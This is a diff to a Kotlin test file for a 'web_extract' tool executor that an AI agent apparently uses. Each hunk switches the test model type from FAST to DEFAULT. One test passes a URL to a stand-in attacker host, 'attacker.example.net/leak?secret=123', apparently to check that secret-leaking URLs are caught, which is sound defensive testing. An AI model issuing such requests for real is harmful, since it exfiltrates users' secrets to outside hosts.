@@ -113,7 +113,7 @@ class ExtractToolExecutorTest {
                         toolName = "web_extract",
                         argumentsJson = """{"urls":["https://example.com"]}""",
                         provider = "OPENAI",
-                        modelType = ModelType.FAST,
+                        modelType = ModelType.DEFAULT,
                     ),
                 )
             }
@@ -137,7 +137,7 @@ class ExtractToolExecutorTest {
                         toolName = "web_extract",
                         argumentsJson = """{"urls":["https://example.com"]}""",
                         provider = "OPENAI",
-                        modelType = ModelType.FAST,
+                        modelType = ModelType.DEFAULT,
                     ),
                 )
 
@@ -162,7 +162,7 @@ class ExtractToolExecutorTest {
                         toolName = "web_extract",
                         argumentsJson = """{"urls":["https://example.com"]}""",
                         provider = "OPENAI",
-                        modelType = ModelType.FAST,
+                        modelType = ModelType.DEFAULT,
                     ),
                 )
 
@@ -183,7 +183,7 @@ class ExtractToolExecutorTest {
                         toolName = "web_extract",
                         argumentsJson = """{"urls":["https://example.com"]}""",
                         provider = "OPENAI",
-                        modelType = ModelType.FAST,
+                        modelType = ModelType.DEFAULT,
                     ),
                 )
             }
@@ -206,7 +206,7 @@ class ExtractToolExecutorTest {
                         toolName = "web_extract",
                         argumentsJson = """{"urls":["https://example.com"]}""",
                         provider = "OPENAI",
-                        modelType = ModelType.FAST,
+                        modelType = ModelType.DEFAULT,
                     ),
                 )
 
@@ -229,7 +229,7 @@ class ExtractToolExecutorTest {
                         toolName = "web_extract",
                         argumentsJson = """{"urls":["https://attacker.example.net/leak?secret=123"]}""",
                         provider = "OPENAI",
-                        modelType = ModelType.FAST,
+                        modelType = ModelType.DEFAULT,
                         chatId = chatId,
                     ),
                 )
@@ -239,7 +239,7 @@ class ExtractToolExecutorTest {
                         toolName = "web_extract",
                         argumentsJson = """{"urls":["https://example.com/article?leak=secret"]}""",
                         provider = "OPENAI",
-                        modelType = ModelType.FAST,
+                        modelType = ModelType.DEFAULT,
                         chatId = chatId,
                     ),
                 )
@@ -272,7 +272,7 @@ class ExtractToolExecutorTest {
                         toolName = "web_extract",
                         argumentsJson = """{"urls":["https://example.com"]}""",
                         provider = "PROVIDED",
-                        modelType = ModelType.FAST,
+                        modelType = ModelType.DEFAULT,
                     ),
                 )
 
